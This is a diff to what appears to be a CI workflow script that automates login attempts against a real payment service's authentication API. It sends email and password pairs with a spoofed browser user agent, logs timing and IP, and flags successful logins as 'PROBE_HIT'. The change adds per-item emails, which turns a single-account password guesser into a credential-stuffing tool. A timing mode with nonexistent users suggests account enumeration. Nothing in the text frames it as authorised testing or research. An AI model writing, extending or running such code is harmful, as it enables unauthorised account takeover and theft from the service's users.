@@ -34,7 +34,12 @@ jobs:
           mode = os.environ.get("MODE", "auth")
           email = os.environ["EMAIL"]
           item = json.loads(os.environ["ITEM"])
-          tag = str(item[0]); vals = [str(x) for x in item[1:]]
+          tag = str(item[0])
+          item_email = email
+          rest = item[1:]
+          if mode == "mix" and len(rest) > 0 and "@" in str(rest[0]):
+              item_email = str(rest[0]); rest = rest[1:]
+          vals = [str(x) for x in rest]
           UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
           def post(url, data):
               req = urllib.request.Request(url, data=json.dumps(data).encode(), method="POST",
@@ -60,10 +65,8 @@ jobs:
           for i, v in enumerate(vals):
               if mode == "cal":
                   payload = {"email": "no-such-user-%s@example.com" % v, "password": "x"}
-              elif mode == "same":
-                  payload = {"email": email, "password": v}
               else:
-                  payload = {"email": email, "password": v}
+                  payload = {"email": item_email, "password": v}
               ts = time.strftime("%H:%M:%S", time.gmtime())
               code, body, ms, hd = post("https://api.nowpayments.io/v1/auth", payload)
               rec = {"tag": tag, "i": i, "code": code, "ms": ms, "body": body[:300], "ip": ip,
@@ -71,7 +74,7 @@ jobs:
               if mode == "cal":
                   rec["q"] = v
               else:
-                  rec["pw"] = v; rec["email"] = email
+                  rec["pw"] = v; rec["email"] = item_email
               print("PROBE_RES " + json.dumps(rec, ensure_ascii=False), flush=True)
               if code == 200:
                   print("PROBE_HIT " + json.dumps({"tag": tag, "i": i, "pw": v, "body": body}, ensure_ascii=False), flush=True)
